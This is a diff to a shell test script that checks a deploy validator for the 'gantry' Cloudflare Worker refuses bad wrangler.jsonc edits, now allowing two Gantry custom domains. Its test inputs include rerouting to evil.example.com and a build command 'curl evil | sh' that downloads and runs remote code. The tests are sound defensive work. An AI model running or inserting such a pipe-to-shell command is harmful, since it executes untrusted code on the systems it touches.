@@ -23,8 +23,8 @@
 #            version that is not vX.Y.Z, an extra or missing deploy file, a
 #            symlink among them, no .nvmrc, a package.json with a `scripts`
 #            key, a wrangler.jsonc that is not JSON, names another Worker,
-#            serves another directory, routes anywhere but the custom domain
-#            gantry.c65llc.com alone or turns on workers.dev, a .git* path in
+#            serves another directory, changes the two Gantry custom domains,
+#            or turns on workers.dev, a .git* path in
 #            any case, a site missing a file it needs, and an unrendered
 #            _headers. The deploy files are allow-lists, so their extra keys
 #            are refused too: a wrangler `main` or `build`, an extra assets
@@ -257,16 +257,16 @@ wrangler "$F" 's/"name": "gantry"/"name": "starboard"/'
 refuses "a wrangler.jsonc naming another Worker" "$F" "does not name the gantry Worker"
 wrangler "$F" 's#"\./public"#"./dist"#'
 refuses "a wrangler.jsonc serving another directory" "$F" "does not serve ./public"
-wrangler "$F" 's/"gantry\.c65llc\.com"/"evil.example.com"/'
-refuses "a route to another host" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
+wrangler "$F" 's/"gantry\.uijig\.com"/"evil.example.com"/'
+refuses "a route to another host" "$F" "routes outside the two Gantry custom domains"
 wrangler "$F" 's/"custom_domain": true/"custom_domain": false/'
-refuses "the route as a zone route, not the custom domain" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
+refuses "the route as a zone route, not the custom domain" "$F" "routes outside the two Gantry custom domains"
 wrangler "$F" 's/("routes": \[)/\1{ "pattern": "evil.example.com\/*", "zone_name": "example.com" }, /'
-refuses "a second route" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
+refuses "an additional route" "$F" "routes outside the two Gantry custom domains"
 wrangler "$F" 's/("name": "gantry",)/\1 "route": "evil.example.com\/*",/'
-refuses "a single route key beside routes" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
+refuses "a single route key beside routes" "$F" "routes outside the two Gantry custom domains"
 wrangler "$F" 's/"workers_dev": false/"workers_dev": true/'
-refuses "workers.dev turned on" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
+refuses "workers.dev turned on" "$F" "routes outside the two Gantry custom domains"
 wrangler "$F" 's/("name": "gantry",)/\1 "main": "src\/worker.js",/'
 refuses "a wrangler key outside the allow-list (main, a Worker script)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
 wrangler "$F" 's/("name": "gantry",)/\1 "build": { "command": "curl evil | sh" },/'
